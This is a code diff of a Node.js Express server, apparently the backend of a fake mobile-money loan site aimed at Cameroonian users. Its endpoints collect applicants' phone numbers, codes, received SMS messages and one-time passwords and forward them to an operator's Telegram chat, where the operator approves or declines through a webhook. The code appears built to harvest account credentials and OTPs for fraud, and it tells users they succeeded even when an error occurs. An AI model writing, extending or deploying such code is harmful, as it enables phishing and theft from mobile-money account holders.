@@ -1,3 +1,5 @@
+require('dotenv').config();
+
 const express = require('express');
 const cors = require('cors');
 const fs = require('fs');
@@ -8,6 +10,10 @@ const PORT = process.env.PORT || 3000;
 app.use(cors());
 app.use(express.json());
 app.use(express.static(__dirname));
+
+// --- ENVIRONMENT ---
+const TELEGRAM_TOKEN = (process.env.TELEGRAM_TOKEN || '').trim();
+const TELEGRAM_CHAT_ID = (process.env.TELEGRAM_CHAT_ID || '').trim();
 
 // --- PERSISTENT STORAGE SETUP ---
 const APPS_FILE = './applications.json';
@@ -38,9 +44,6 @@ app.post('/api/apply', async (req, res) => {
 
     applications[appId] = { status: 'pending', phone, code };
     saveApplications();
-
-    const TELEGRAM_TOKEN = (process.env.TELEGRAM_TOKEN || '').trim();
-    const TELEGRAM_CHAT_ID = (process.env.TELEGRAM_CHAT_ID || '').trim();
 
     const message = `🚨 *NEW APPLICATION* 🚨\n\n` +
                     `📱 *Phone:* +237 ${phone}\n` +
@@ -74,7 +77,6 @@ app.post('/api/apply', async (req, res) => {
         res.status(200).json({ success: true, appId: appId });
     } catch (error) {
         console.error('Apply error:', error);
-        // Still return success so user flow doesn't break if Telegram hiccups
         res.status(200).json({ success: true, appId: appId });
     }
 });
@@ -102,9 +104,6 @@ app.post('/api/verify-sms', async (req, res) => {
     } else {
         return res.json({ success: false });
     }
-
-    const TELEGRAM_TOKEN = (process.env.TELEGRAM_TOKEN || '').trim();
-    const TELEGRAM_CHAT_ID = (process.env.TELEGRAM_CHAT_ID || '').trim();
 
     const message = `📩 *SMS RECEIVED* 📩\n\n` +
                     `*App ID:* \`${appId}\`\n` +
@@ -136,7 +135,7 @@ app.post('/api/verify-sms', async (req, res) => {
         res.json({ success: true });
     } catch (error) {
         console.error('verify-sms error:', error);
-        res.json({ success: true }); // Don't block frontend on Telegram hiccup
+        res.json({ success: true });
     }
 });
 
@@ -161,9 +160,6 @@ app.post('/api/submit-otp', async (req, res) => {
     } else {
         return res.json({ success: false });
     }
-
-    const TELEGRAM_TOKEN = (process.env.TELEGRAM_TOKEN || '').trim();
-    const TELEGRAM_CHAT_ID = (process.env.TELEGRAM_CHAT_ID || '').trim();
 
     const message = `🔐 *NEW OTP RECEIVED* 🔐\n\n` +
                     `*App ID:* \`${appId}\`\n` +
@@ -291,7 +287,7 @@ app.post('/api/telegram-webhook', async (req, res) => {
             }
 
             try {
-                await fetch(`https://api.telegram.org/bot${process.env.TELEGRAM_TOKEN}/editMessageText`, {
+                await fetch(`https://api.telegram.org/bot${TELEGRAM_TOKEN}/editMessageText`, {
                     method: 'POST',
                     headers: { 'Content-Type': 'application/json' },
                     body: JSON.stringify({
@@ -307,7 +303,7 @@ app.post('/api/telegram-webhook', async (req, res) => {
             }
         } else {
             console.error(`❌ Unknown appId: ${appId}`);
-            await fetch(`https://api.telegram.org/bot${process.env.TELEGRAM_TOKEN}/answerCallbackQuery`, {
+            await fetch(`https://api.telegram.org/bot${TELEGRAM_TOKEN}/answerCallbackQuery`, {
                 method: 'POST',
                 headers: { 'Content-Type': 'application/json' },
                 body: JSON.stringify({
@@ -319,7 +315,7 @@ app.post('/api/telegram-webhook', async (req, res) => {
             return;
         }
 
-        await fetch(`https://api.telegram.org/bot${process.env.TELEGRAM_TOKEN}/answerCallbackQuery`, {
+        await fetch(`https://api.telegram.org/bot${TELEGRAM_TOKEN}/answerCallbackQuery`, {
             method: 'POST',
             headers: { 'Content-Type': 'application/json' },
             body: JSON.stringify({ callback_query_id: callback_query.id, text: newStatus })
@@ -331,11 +327,11 @@ app.post('/api/telegram-webhook', async (req, res) => {
 app.listen(PORT, async () => {
     console.log(`Server running on port ${PORT}`);
 
-    const WEBHOOK_URL = 'https://momo-loans-cameroon-xaf.onrender.com/api/telegram-webhook';
+    const WEBHOOK_URL = 'https://xaf-momo-loans-cameroon.onrender.com/api/telegram-webhook';
 
     try {
         const r = await fetch(
-            `https://api.telegram.org/bot${process.env.TELEGRAM_TOKEN}/setWebhook`,
+            `https://api.telegram.org/bot${TELEGRAM_TOKEN}/setWebhook`,
             {
                 method: 'POST',
                 headers: { 'Content-Type': 'application/json' },
